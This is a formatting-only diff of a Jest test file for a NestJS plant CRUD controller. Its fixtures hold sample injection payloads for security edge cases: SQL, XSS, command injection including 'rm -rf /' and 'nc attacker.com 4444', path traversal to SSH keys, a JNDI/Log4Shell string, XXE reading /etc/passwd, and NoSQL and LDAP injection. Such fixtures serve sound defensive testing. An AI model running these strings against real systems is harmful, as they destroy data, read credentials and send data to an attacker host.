@@ -4,7 +4,10 @@ import { PlantController } from './plant.controller';
 import { PlantService } from '../plant.service';
 import { PlantRequestDto } from './dto/PlantRequestDto';
 import { PlantEntity } from '../domain/entity/PlantEntity';
-import { PagingDataResponse, PagingRequestDto } from 'src/core/domain/DataTransferObject';
+import {
+  PagingDataResponse,
+  PagingRequestDto,
+} from 'src/core/domain/DataTransferObject';
 
 // Test Data Factory untuk Plant Controller
 class PlantTestDataFactory {
@@ -16,7 +19,7 @@ class PlantTestDataFactory {
       createdBy: 'admin',
       createdDt: '2023-01-01T00:00:00.000Z',
       changedBy: 'admin',
-      changedDt: '2023-01-01T00:00:00.000Z'
+      changedDt: '2023-01-01T00:00:00.000Z',
     };
   }
 
@@ -26,7 +29,7 @@ class PlantTestDataFactory {
       companyId: 'COMPANY001',
       plantNm: 'Minimal Plant',
       createdBy: 'user',
-      changedBy: 'user'
+      changedBy: 'user',
     };
   }
 
@@ -38,7 +41,7 @@ class PlantTestDataFactory {
       dto.createdBy,
       dto.createdDt ? new Date(dto.createdDt) : new Date(),
       dto.changedBy || dto.createdBy,
-      dto.changedDt ? new Date(dto.changedDt) : new Date()
+      dto.changedDt ? new Date(dto.changedDt) : new Date(),
     );
   }
 
@@ -48,7 +51,7 @@ class PlantTestDataFactory {
       limit: 10,
       quickSearch: '',
       search: [],
-      sort: []
+      sort: [],
     };
   }
 
@@ -58,7 +61,7 @@ class PlantTestDataFactory {
       data: [entity],
       totalItems: 1,
       currentPage: 1,
-      totalPages: 1
+      totalPages: 1,
     };
   }
 }
@@ -121,11 +124,14 @@ describe('PlantController', () => {
           limit: 25,
           quickSearch: 'factory',
           search: [
-            { field: 'plantNm', type: 'string', operator: 'like', value: 'test' }
+            {
+              field: 'plantNm',
+              type: 'string',
+              operator: 'like',
+              value: 'test',
+            },
           ],
-          sort: [
-            { field: 'createdDt', direction: 'desc' }
-          ]
+          sort: [{ field: 'createdDt', direction: 'desc' }],
         };
         const expectedResponse = PlantTestDataFactory.createPagingResponse();
         mockService.paging.mockResolvedValue(expectedResponse);
@@ -145,7 +151,7 @@ describe('PlantController', () => {
           limit: 0,
           quickSearch: '',
           search: [],
-          sort: []
+          sort: [],
         };
         const expectedResponse = PlantTestDataFactory.createPagingResponse();
         mockService.paging.mockResolvedValue(expectedResponse);
@@ -163,7 +169,7 @@ describe('PlantController', () => {
         const filters: PagingRequestDto = {
           quickSearch: 'test',
           search: [],
-          sort: []
+          sort: [],
         };
         const expectedResponse = PlantTestDataFactory.createPagingResponse();
         mockService.paging.mockResolvedValue(expectedResponse);
@@ -185,11 +191,13 @@ describe('PlantController', () => {
           limit: 10,
           quickSearch: '',
           search: [],
-          sort: []
+          sort: [],
         };
 
         // Act & Assert
-        await expect(controller.getAll(filters)).rejects.toThrow(BadRequestException);
+        await expect(controller.getAll(filters)).rejects.toThrow(
+          BadRequestException,
+        );
       });
 
       it('harus throw BadRequestException untuk limit invalid (non-numeric)', async () => {
@@ -199,11 +207,13 @@ describe('PlantController', () => {
           limit: 'invalid',
           quickSearch: '',
           search: [],
-          sort: []
+          sort: [],
         };
 
         // Act & Assert
-        await expect(controller.getAll(filters)).rejects.toThrow(BadRequestException);
+        await expect(controller.getAll(filters)).rejects.toThrow(
+          BadRequestException,
+        );
       });
 
       it('harus throw BadRequestException untuk page kurang dari 1', async () => {
@@ -213,11 +223,13 @@ describe('PlantController', () => {
           limit: 10,
           quickSearch: '',
           search: [],
-          sort: []
+          sort: [],
         };
 
         // Act & Assert
-        await expect(controller.getAll(filters)).rejects.toThrow(BadRequestException);
+        await expect(controller.getAll(filters)).rejects.toThrow(
+          BadRequestException,
+        );
       });
 
       it('harus throw BadRequestException untuk limit negatif', async () => {
@@ -227,11 +239,13 @@ describe('PlantController', () => {
           limit: -1,
           quickSearch: '',
           search: [],
-          sort: []
+          sort: [],
         };
 
         // Act & Assert
-        await expect(controller.getAll(filters)).rejects.toThrow(BadRequestException);
+        await expect(controller.getAll(filters)).rejects.toThrow(
+          BadRequestException,
+        );
       });
 
       it('harus melempar error ketika service.paging gagal', async () => {
@@ -241,7 +255,9 @@ describe('PlantController', () => {
         mockService.paging.mockRejectedValue(error);
 
         // Act & Assert
-        await expect(controller.getAll(filters)).rejects.toThrow('Database connection failed');
+        await expect(controller.getAll(filters)).rejects.toThrow(
+          'Database connection failed',
+        );
         expect(service.paging).toHaveBeenCalledWith(filters);
       });
     });
@@ -254,7 +270,7 @@ describe('PlantController', () => {
           limit: 10,
           quickSearch: '',
           search: [],
-          sort: []
+          sort: [],
         };
         const expectedResponse = PlantTestDataFactory.createPagingResponse();
         mockService.paging.mockResolvedValue(expectedResponse);
@@ -274,7 +290,7 @@ describe('PlantController', () => {
           limit: Number.MAX_SAFE_INTEGER,
           quickSearch: '',
           search: [],
-          sort: []
+          sort: [],
         };
         const expectedResponse = PlantTestDataFactory.createPagingResponse();
         mockService.paging.mockResolvedValue(expectedResponse);
@@ -294,7 +310,7 @@ describe('PlantController', () => {
           limit: 10,
           quickSearch: '',
           search: [],
-          sort: []
+          sort: [],
         };
         const expectedResponse = PlantTestDataFactory.createPagingResponse();
         mockService.paging.mockResolvedValue(expectedResponse);
@@ -316,7 +332,7 @@ describe('PlantController', () => {
           limit: 10,
           quickSearch: "'; DROP TABLE plants; --",
           search: [],
-          sort: []
+          sort: [],
         };
         const expectedResponse = PlantTestDataFactory.createPagingResponse();
         mockService.paging.mockResolvedValue(expectedResponse);
@@ -336,9 +352,14 @@ describe('PlantController', () => {
           limit: 10,
           quickSearch: '',
           search: [
-            { field: 'plantNm', type: 'string', operator: 'like', value: '<script>alert("XSS")</script>' }
+            {
+              field: 'plantNm',
+              type: 'string',
+              operator: 'like',
+              value: '<script>alert("XSS")</script>',
+            },
           ],
-          sort: []
+          sort: [],
         };
         const expectedResponse = PlantTestDataFactory.createPagingResponse();
         mockService.paging.mockResolvedValue(expectedResponse);
@@ -358,7 +379,7 @@ describe('PlantController', () => {
           limit: 10,
           quickSearch: '',
           search: 'malformed json {[',
-          sort: []
+          sort: [],
         };
         const expectedResponse = PlantTestDataFactory.createPagingResponse();
         mockService.paging.mockResolvedValue(expectedResponse);
@@ -387,7 +408,7 @@ describe('PlantController', () => {
         // Assert
         expect(service.create).toHaveBeenCalledTimes(1);
         expect(result).toEqual(expectedEntity);
-        
+
         // Verify the service was called with a PlantEntity
         const calledArgs = mockService.create.mock.calls[0][0];
         expect(calledArgs).toBeInstanceOf(PlantEntity);
@@ -421,7 +442,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: 'Same ChangedBy Plant',
           createdBy: 'admin',
-          changedBy: 'admin' // changedBy sama dengan createdBy
+          changedBy: 'admin', // changedBy sama dengan createdBy
         };
         const expectedEntity = PlantTestDataFactory.createPlantEntity(dto);
         mockService.create.mockResolvedValue(expectedEntity);
@@ -431,7 +452,7 @@ describe('PlantController', () => {
 
         // Assert
         expect(service.create).toHaveBeenCalledTimes(1);
-        
+
         const calledArgs = mockService.create.mock.calls[0][0];
         expect(calledArgs.changedBy).toBe(dto.changedBy); // changedBy sudah ada di dto
       });
@@ -445,11 +466,13 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: 'admin',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
 
         // Act & Assert
-        await expect(controller.create(dto)).rejects.toThrow(BadRequestException);
+        await expect(controller.create(dto)).rejects.toThrow(
+          BadRequestException,
+        );
         await expect(controller.create(dto)).rejects.toThrow('Invalid');
       });
 
@@ -460,11 +483,13 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: '',
           createdBy: 'admin',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
 
         // Act & Assert
-        await expect(controller.create(dto)).rejects.toThrow(BadRequestException);
+        await expect(controller.create(dto)).rejects.toThrow(
+          BadRequestException,
+        );
         await expect(controller.create(dto)).rejects.toThrow('Invalid');
       });
 
@@ -475,11 +500,13 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: '',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
 
         // Act & Assert
-        await expect(controller.create(dto)).rejects.toThrow(BadRequestException);
+        await expect(controller.create(dto)).rejects.toThrow(
+          BadRequestException,
+        );
         await expect(controller.create(dto)).rejects.toThrow('Invalid');
       });
 
@@ -490,11 +517,13 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: 'admin',
-          changedBy: ''
+          changedBy: '',
         };
 
         // Act & Assert
-        await expect(controller.create(dto)).rejects.toThrow(BadRequestException);
+        await expect(controller.create(dto)).rejects.toThrow(
+          BadRequestException,
+        );
         await expect(controller.create(dto)).rejects.toThrow('Invalid');
       });
 
@@ -504,11 +533,13 @@ describe('PlantController', () => {
           plantId: undefined,
           plantNm: 'Test Plant',
           createdBy: 'admin',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
 
         // Act & Assert
-        await expect(controller.create(dto)).rejects.toThrow(BadRequestException);
+        await expect(controller.create(dto)).rejects.toThrow(
+          BadRequestException,
+        );
         await expect(controller.create(dto)).rejects.toThrow('Invalid');
       });
 
@@ -519,11 +550,13 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: null,
           createdBy: 'admin',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
 
         // Act & Assert
-        await expect(controller.create(dto)).rejects.toThrow(BadRequestException);
+        await expect(controller.create(dto)).rejects.toThrow(
+          BadRequestException,
+        );
         await expect(controller.create(dto)).rejects.toThrow('Invalid');
       });
 
@@ -534,7 +567,9 @@ describe('PlantController', () => {
         mockService.create.mockRejectedValue(error);
 
         // Act & Assert
-        await expect(controller.create(dto)).rejects.toThrow(BadRequestException);
+        await expect(controller.create(dto)).rejects.toThrow(
+          BadRequestException,
+        );
         await expect(controller.create(dto)).rejects.toThrow('Invalid');
       });
     });
@@ -547,11 +582,13 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: 'admin',
-          changedBy: NaN
+          changedBy: NaN,
         };
 
         // Act & Assert
-        await expect(controller.create(dto)).rejects.toThrow(BadRequestException);
+        await expect(controller.create(dto)).rejects.toThrow(
+          BadRequestException,
+        );
         await expect(controller.create(dto)).rejects.toThrow('Invalid');
       });
 
@@ -564,7 +601,7 @@ describe('PlantController', () => {
           createdBy: 'admin',
           changedBy: 'admin',
           createdDt: 'invalid-date',
-          changedDt: 'invalid-date'
+          changedDt: 'invalid-date',
         };
 
         // Akan tetap berhasil karena new Date('invalid-date') menghasilkan Invalid Date
@@ -588,7 +625,7 @@ describe('PlantController', () => {
           companyId: longString,
           plantNm: longString,
           createdBy: longString,
-          changedBy: longString
+          changedBy: longString,
         };
         const expectedEntity = PlantTestDataFactory.createPlantEntity(dto);
         mockService.create.mockResolvedValue(expectedEntity);
@@ -610,7 +647,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: 'admin',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
         const expectedEntity = PlantTestDataFactory.createPlantEntity(dto);
         mockService.create.mockResolvedValue(expectedEntity);
@@ -630,7 +667,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: '<script>alert("XSS")</script>',
           createdBy: 'admin',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
         const expectedEntity = PlantTestDataFactory.createPlantEntity(dto);
         mockService.create.mockResolvedValue(expectedEntity);
@@ -650,7 +687,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: 'Plant; rm -rf /',
           createdBy: 'admin && whoami',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
         const expectedEntity = PlantTestDataFactory.createPlantEntity(dto);
         mockService.create.mockResolvedValue(expectedEntity);
@@ -670,7 +707,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: '..\\windows\\system32',
           createdBy: 'admin',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
         const expectedEntity = PlantTestDataFactory.createPlantEntity(dto);
         mockService.create.mockResolvedValue(expectedEntity);
@@ -690,7 +727,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: '\u007F\uFEFF Plant',
           createdBy: 'admin\u200B',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
         const expectedEntity = PlantTestDataFactory.createPlantEntity(dto);
         mockService.create.mockResolvedValue(expectedEntity);
@@ -710,7 +747,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: '{"$ne": null}',
           createdBy: '{\"$gt\": \"\"}',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
         const expectedEntity = PlantTestDataFactory.createPlantEntity(dto);
         mockService.create.mockResolvedValue(expectedEntity);
@@ -738,7 +775,7 @@ describe('PlantController', () => {
           dto.createdBy,
           dto.createdDt ? new Date(dto.createdDt) : new Date(),
           dto.changedBy || dto.createdBy,
-          dto.changedDt ? new Date(dto.changedDt) : new Date()
+          dto.changedDt ? new Date(dto.changedDt) : new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -763,7 +800,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY002',
           plantNm: 'Updated Plant Name',
           createdBy: 'original_user',
-          changedBy: 'updater'
+          changedBy: 'updater',
         };
         const expectedEntity = new PlantEntity(
           id, // ID from path parameter
@@ -772,7 +809,7 @@ describe('PlantController', () => {
           dto.createdBy,
           new Date(),
           dto.changedBy || dto.createdBy,
-          new Date()
+          new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -797,7 +834,7 @@ describe('PlantController', () => {
           createdBy: 'admin',
           createdDt: '2022-01-01T00:00:00.000Z',
           changedBy: 'updater',
-          changedDt: '2023-06-15T12:30:00.000Z'
+          changedDt: '2023-06-15T12:30:00.000Z',
         };
         const expectedEntity = new PlantEntity(
           id,
@@ -806,7 +843,7 @@ describe('PlantController', () => {
           dto.createdBy,
           dto.createdDt ? new Date(dto.createdDt) : new Date(),
           dto.changedBy || dto.createdBy,
-          dto.changedDt ? new Date(dto.changedDt) : new Date()
+          dto.changedDt ? new Date(dto.changedDt) : new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -828,7 +865,9 @@ describe('PlantController', () => {
         mockService.update.mockRejectedValue(error);
 
         // Act & Assert
-        await expect(controller.update(id, dto)).rejects.toThrow('Update failed');
+        await expect(controller.update(id, dto)).rejects.toThrow(
+          'Update failed',
+        );
         expect(service.update).toHaveBeenCalledTimes(1);
       });
 
@@ -840,7 +879,9 @@ describe('PlantController', () => {
         mockService.update.mockRejectedValue(error);
 
         // Act & Assert
-        await expect(controller.update(id, dto)).rejects.toThrow('Plant not found');
+        await expect(controller.update(id, dto)).rejects.toThrow(
+          'Plant not found',
+        );
         expect(service.update).toHaveBeenCalledTimes(1);
       });
 
@@ -852,7 +893,9 @@ describe('PlantController', () => {
         mockService.update.mockRejectedValue(error);
 
         // Act & Assert
-        await expect(controller.update(id, dto)).rejects.toThrow('Validation failed');
+        await expect(controller.update(id, dto)).rejects.toThrow(
+          'Validation failed',
+        );
       });
     });
 
@@ -868,7 +911,7 @@ describe('PlantController', () => {
           dto.createdBy,
           new Date(),
           dto.changedBy || dto.createdBy,
-          new Date()
+          new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -892,7 +935,7 @@ describe('PlantController', () => {
           dto.createdBy,
           new Date(),
           dto.changedBy || dto.createdBy,
-          new Date()
+          new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -915,9 +958,9 @@ describe('PlantController', () => {
           createdBy: 'admin',
           createdDt: 'not-a-date',
           changedBy: 'admin',
-          changedDt: 'also-not-a-date'
+          changedDt: 'also-not-a-date',
         };
-        
+
         const expectedEntity = new PlantEntity(
           id,
           dto.companyId,
@@ -925,7 +968,7 @@ describe('PlantController', () => {
           dto.createdBy,
           new Date('not-a-date'), // Invalid Date object
           dto.changedBy || dto.createdBy,
-          new Date('also-not-a-date') // Invalid Date object
+          new Date('also-not-a-date'), // Invalid Date object
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -950,7 +993,7 @@ describe('PlantController', () => {
           dto.createdBy,
           new Date(),
           dto.changedBy || dto.createdBy,
-          new Date()
+          new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -971,7 +1014,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: '<script>alert("Updated XSS")</script>',
           createdBy: '<img src=x onerror=alert("XSS")>',
-          changedBy: '<svg onload=alert("XSS")>'
+          changedBy: '<svg onload=alert("XSS")>',
         };
         const expectedEntity = new PlantEntity(
           id,
@@ -980,7 +1023,7 @@ describe('PlantController', () => {
           dto.createdBy,
           new Date(),
           dto.changedBy || dto.createdBy,
-          new Date()
+          new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -1000,7 +1043,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: 'Plant `whoami`',
           createdBy: 'admin && cat /etc/passwd',
-          changedBy: 'user | nc attacker.com 4444'
+          changedBy: 'user | nc attacker.com 4444',
         };
         const expectedEntity = new PlantEntity(
           id,
@@ -1009,7 +1052,7 @@ describe('PlantController', () => {
           dto.createdBy,
           new Date(),
           dto.changedBy || dto.createdBy,
-          new Date()
+          new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -1029,7 +1072,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: '..\\windows\\system32\\config',
           createdBy: '../../../../root/.ssh/id_rsa',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
         const expectedEntity = new PlantEntity(
           id,
@@ -1038,7 +1081,7 @@ describe('PlantController', () => {
           dto.createdBy,
           new Date(),
           dto.changedBy || dto.createdBy,
-          new Date()
+          new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -1058,7 +1101,7 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: 'Plant\u200B\u200C\u200D',
           createdBy: 'admin\u2028\u2029',
-          changedBy: '\uFFFE\uFFFF'
+          changedBy: '\uFFFE\uFFFF',
         };
         const expectedEntity = new PlantEntity(
           id,
@@ -1067,7 +1110,7 @@ describe('PlantController', () => {
           dto.createdBy,
           new Date(),
           dto.changedBy || dto.createdBy,
-          new Date()
+          new Date(),
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -1089,7 +1132,7 @@ describe('PlantController', () => {
           createdBy: 'admin',
           createdDt: 'O:8:"stdClass":1:{s:4:"exec";s:10:"rm -rf /";}',
           changedBy: 'admin',
-          changedDt: '${jndi:ldap://attacker.com/exploit}'
+          changedDt: '${jndi:ldap://attacker.com/exploit}',
         };
         const expectedEntity = new PlantEntity(
           id,
@@ -1098,7 +1141,7 @@ describe('PlantController', () => {
           dto.createdBy,
           dto.createdDt ? new Date(dto.createdDt) : new Date(), // Will be Invalid Date
           dto.changedBy || dto.createdBy,
-          dto.changedDt ? new Date(dto.changedDt) : new Date() // Will be Invalid Date
+          dto.changedDt ? new Date(dto.changedDt) : new Date(), // Will be Invalid Date
         );
         mockService.update.mockResolvedValue(expectedEntity);
 
@@ -1185,7 +1228,9 @@ describe('PlantController', () => {
         mockService.delete.mockRejectedValue(error);
 
         // Act & Assert
-        await expect(controller.delete(id)).rejects.toThrow('Cannot delete plant with existing references');
+        await expect(controller.delete(id)).rejects.toThrow(
+          'Cannot delete plant with existing references',
+        );
       });
 
       it('harus melempar error untuk database connection failure', async () => {
@@ -1195,7 +1240,9 @@ describe('PlantController', () => {
         mockService.delete.mockRejectedValue(error);
 
         // Act & Assert
-        await expect(controller.delete(id)).rejects.toThrow('Database connection lost');
+        await expect(controller.delete(id)).rejects.toThrow(
+          'Database connection lost',
+        );
       });
     });
 
@@ -1321,7 +1368,8 @@ describe('PlantController', () => {
 
       it('harus menangani XML/XXE injection attempt dalam ID', async () => {
         // Arrange
-        const id = '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>';
+        const id =
+          '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>';
         mockService.delete.mockResolvedValue(undefined);
 
         // Act
@@ -1367,7 +1415,7 @@ describe('PlantController', () => {
         const dto = PlantTestDataFactory.createValidPlantRequestDto();
         const entity = PlantTestDataFactory.createPlantEntity(dto);
         const pagingResponse = PlantTestDataFactory.createPagingResponse();
-        
+
         mockService.create.mockResolvedValue(entity);
         mockService.paging.mockResolvedValue(pagingResponse);
         mockService.update.mockResolvedValue(entity);
@@ -1379,7 +1427,9 @@ describe('PlantController', () => {
         expect(created).toEqual(entity);
 
         // Read (Paging)
-        const paged = await controller.getAll(PlantTestDataFactory.createPagingRequest());
+        const paged = await controller.getAll(
+          PlantTestDataFactory.createPagingRequest(),
+        );
         expect(paged).toEqual(pagingResponse);
 
         // Update
@@ -1404,14 +1454,16 @@ describe('PlantController', () => {
           companyId: `COMPANY${String(i + 1).padStart(3, '0')}`,
           plantNm: `Plant ${i + 1}`,
           createdBy: 'admin',
-          changedBy: 'admin'
+          changedBy: 'admin',
         }));
-        
-        mockService.create.mockImplementation((entity) => Promise.resolve(entity));
+
+        mockService.create.mockImplementation((entity) =>
+          Promise.resolve(entity),
+        );
 
         // Act
         const results = await Promise.all(
-          requests.map(req => controller.create(req))
+          requests.map((req) => controller.create(req)),
         );
 
         // Assert
@@ -1428,33 +1480,61 @@ describe('PlantController', () => {
         // Arrange
         const dto = PlantTestDataFactory.createValidPlantRequestDto();
         const systemError = new Error('System-wide failure');
-        
+
         mockService.create.mockRejectedValue(systemError);
         mockService.update.mockRejectedValue(systemError);
         mockService.delete.mockRejectedValue(systemError);
 
         // Act & Assert
-        await expect(controller.create(dto)).rejects.toThrow(BadRequestException);
-        await expect(controller.update(dto.plantId, dto)).rejects.toThrow('System-wide failure');
-        await expect(controller.delete(dto.plantId)).rejects.toThrow('System-wide failure');
+        await expect(controller.create(dto)).rejects.toThrow(
+          BadRequestException,
+        );
+        await expect(controller.update(dto.plantId, dto)).rejects.toThrow(
+          'System-wide failure',
+        );
+        await expect(controller.delete(dto.plantId)).rejects.toThrow(
+          'System-wide failure',
+        );
       });
 
       it('harus menangani partial failure dalam batch operations', async () => {
         // Arrange
         const requests = [
-          { plantId: 'PLANT1', companyId: 'COMPANY001', plantNm: 'Plant 1', createdBy: 'admin', changedBy: 'admin' },
-          { plantId: 'PLANT2', companyId: 'COMPANY002', plantNm: 'Plant 2', createdBy: 'admin', changedBy: 'admin' },
-          { plantId: 'PLANT3', companyId: 'COMPANY003', plantNm: 'Plant 3', createdBy: 'admin', changedBy: 'admin' },
+          {
+            plantId: 'PLANT1',
+            companyId: 'COMPANY001',
+            plantNm: 'Plant 1',
+            createdBy: 'admin',
+            changedBy: 'admin',
+          },
+          {
+            plantId: 'PLANT2',
+            companyId: 'COMPANY002',
+            plantNm: 'Plant 2',
+            createdBy: 'admin',
+            changedBy: 'admin',
+          },
+          {
+            plantId: 'PLANT3',
+            companyId: 'COMPANY003',
+            plantNm: 'Plant 3',
+            createdBy: 'admin',
+            changedBy: 'admin',
+          },
         ];
-        
+
         mockService.create
-          .mockResolvedValueOnce(PlantTestDataFactory.createPlantEntity(requests[0]))
+          .mockResolvedValueOnce(
+            PlantTestDataFactory.createPlantEntity(requests[0]),
+          )
           .mockRejectedValueOnce(new Error('Failed to create PLANT2'))
-          .mockResolvedValueOnce(PlantTestDataFactory.createPlantEntity(requests[2]));
+          .mockResolvedValueOnce(
+            PlantTestDataFactory.createPlantEntity(requests[2]),
+          );
 
         // Act
         const results = await Promise.allSettled(
-          requests.map(req => controller.create(req))
+          requests.map((req) => controller.create(req)),
         );
 
         // Assert
@@ -1469,7 +1549,7 @@ describe('PlantController', () => {
         // Arrange
         const dto = PlantTestDataFactory.createValidPlantRequestDto();
         const entity = PlantTestDataFactory.createPlantEntity(dto);
-        
+
         mockService.create.mockResolvedValue(entity);
         mockService.update.mockResolvedValue(entity);
         mockService.delete.mockResolvedValue(undefined);
@@ -1494,12 +1574,14 @@ describe('PlantController', () => {
             companyId: `STRESS_COMPANY${i}`,
             plantNm: `Stress Plant ${i}`,
             createdBy: 'admin',
-            changedBy: 'admin'
+            changedBy: 'admin',
           };
           return controller.create(dto);
         });
-        
-        mockService.create.mockImplementation((entity) => Promise.resolve(entity));
+
+        mockService.create.mockImplementation((entity) =>
+          Promise.resolve(entity),
+        );
 
         // Act
         const results = await Promise.all(operations);
@@ -1520,8 +1602,10 @@ describe('PlantController', () => {
           '{"$ne": null}',
           'admin)(|(password=*))',
         ];
-        
-        mockService.create.mockImplementation((entity) => Promise.resolve(entity));
+
+        mockService.create.mockImplementation((entity) =>
+          Promise.resolve(entity),
+        );
 
         // Act
         const results = await Promise.all(
@@ -1531,10 +1615,10 @@ describe('PlantController', () => {
               companyId: 'COMPANY001',
               plantNm: payload,
               createdBy: payload,
-              changedBy: 'admin'
+              changedBy: 'admin',
             };
             return controller.create(dto);
-          })
+          }),
         );
 
         // Assert
@@ -1550,10 +1634,12 @@ describe('PlantController', () => {
           companyId: 'COMPANY001',
           plantNm: '<script>alert("hack")</script>',
           createdBy: 'admin; rm -rf /',
-          changedBy: 'admin'
+          changedBy: 'admin',
         };
-        
-        mockService.create.mockImplementation((entity) => Promise.resolve(entity));
+
+        mockService.create.mockImplementation((entity) =>
+          Promise.resolve(entity),
+        );
 
         // Act
         const results = await Promise.all([
@@ -1569,4 +1655,3 @@ describe('PlantController', () => {
     });
   });
 });
-
